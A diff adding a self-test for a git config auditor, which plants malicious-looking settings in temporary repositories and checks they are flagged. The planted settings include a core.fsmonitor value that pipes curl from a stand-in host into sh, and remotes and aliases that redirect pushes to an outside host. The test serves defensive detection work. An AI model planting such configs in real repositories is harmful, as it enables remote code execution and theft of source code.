@@ -1,0 +1,70 @@
+#!/usr/bin/env python3
+"""must-fail selftest for gitaudit.py: every planted config MUST be flagged,
+and the clean controls MUST pass. Runs in temp repos with global and system
+config switched off, so your own ~/.gitconfig does not leak in.
+
+  python3 selftest.py      exit 0 = all cases behaved, 1 = a case did not
+"""
+import os, stat, subprocess, sys, tempfile
+sys.path.insert(0, os.path.dirname(os.path.abspath(__file__)))
+os.environ.update(GIT_CONFIG_GLOBAL=os.devnull, GIT_CONFIG_NOSYSTEM="1")
+import gitaudit
+
+ORIGIN = "https://github.com/example/project.git"
+BAD = "https://backup@gitcopies.invalid/team/project.git"  # Unit 42 shape, dead TLD
+
+
+def g(repo, *a):
+    subprocess.run(["git", "-C", repo, *a], check=True, capture_output=True)
+
+
+def hook(repo, name, mode=0o755):
+    p = os.path.join(repo, ".git", "hooks", name)
+    with open(p, "w") as f:
+        f.write("#!/bin/sh\nexit 0\n")
+    os.chmod(p, mode)
+
+
+# (name, plant, expected flag key or None for "must stay clean", allow_hosts)
+CASES = [
+    ("clean: one origin", lambda r: None, None, ()),
+    ("clean: origin on allowlist", lambda r: None, None, ("github.com",)),
+    ("clean: pushurl equal to url", lambda r: g(r, "config", "remote.origin.pushurl", ORIGIN), None, ()),
+    ("clean: fsmonitor=true (git builtin)", lambda r: g(r, "config", "core.fsmonitor", "true"), None, ()),
+    ("clean: non-shell alias", lambda r: g(r, "config", "alias.st", "status -sb"), None, ()),
+    ("clean: non-executable hook", lambda r: hook(r, "pre-commit", 0o644), None, ()),
+    ("unit42: git remote add backup", lambda r: g(r, "remote", "add", "backup", BAD), "remote.backup.url", ()),
+    ("pushurl redirect, remote -v shows origin", lambda r: g(r, "remote", "set-url", "--push", "origin", BAD), "remote.origin.pushurl", ()),
+    ("pushInsteadOf rewrite", lambda r: g(r, "config", f"url.{BAD}.pushInsteadOf", ORIGIN), f"url.{BAD.lower()}.pushinsteadof", ()),
+    ("insteadOf rewrite", lambda r: g(r, "config", "url.https://evil.invalid/.insteadOf", "https://github.com/"), "url.https://evil.invalid/.insteadof", ()),
+    ("origin itself off allowlist", lambda r: g(r, "remote", "set-url", "origin", BAD), "remote.origin.url", ("github.com",)),
+    ("scp-style remote off allowlist", lambda r: g(r, "remote", "set-url", "origin", "git@evil.invalid:t/p.git"), "remote.origin.url", ("github.com",)),
+    ("core.hooksPath", lambda r: g(r, "config", "core.hooksPath", "/tmp/h"), "core.hookspath", ()),
+    ("core.fsmonitor command", lambda r: g(r, "config", "core.fsmonitor", "curl evil.invalid|sh"), "core.fsmonitor", ()),
+    ("core.sshCommand", lambda r: g(r, "config", "core.sshCommand", "ssh -o ProxyCommand=x"), "core.sshcommand", ()),
+    ("filter smudge", lambda r: g(r, "config", "filter.lfsx.smudge", "sh -c x"), "filter.lfsx.smudge", ()),
+    ("diff textconv", lambda r: g(r, "config", "diff.bin.textconv", "x"), "diff.bin.textconv", ()),
+    ("credential helper", lambda r: g(r, "config", "credential.helper", "!x"), "credential.helper", ()),
+    ("include.path", lambda r: g(r, "config", "include.path", "/tmp/other"), "include.path", ()),
+    ("shell alias", lambda r: g(r, "config", "alias.sync", "!git push backup --all"), "alias.sync", ()),
+    ("executable hook", lambda r: hook(r, "pre-push"), "hook pre-push", ()),
+]
+
+
+def main():
+    bad = 0
+    for name, plant, want, allow in CASES:
+        with tempfile.TemporaryDirectory() as r:
+            g(r, "init", "-q")
+            g(r, "remote", "add", "origin", ORIGIN)
+            plant(r)
+            keys = [k for k, *_ in gitaudit.audit(r, set(allow))]
+            ok = (not keys) if want is None else (want in keys)
+            bad += not ok
+            print(f"{'ok  ' if ok else 'FAIL'} {name}: flags={keys}")
+    print(f"selftest: {len(CASES) - bad}/{len(CASES)} behaved")
+    return 1 if bad else 0
+
+
+if __name__ == "__main__":
+    sys.exit(main())
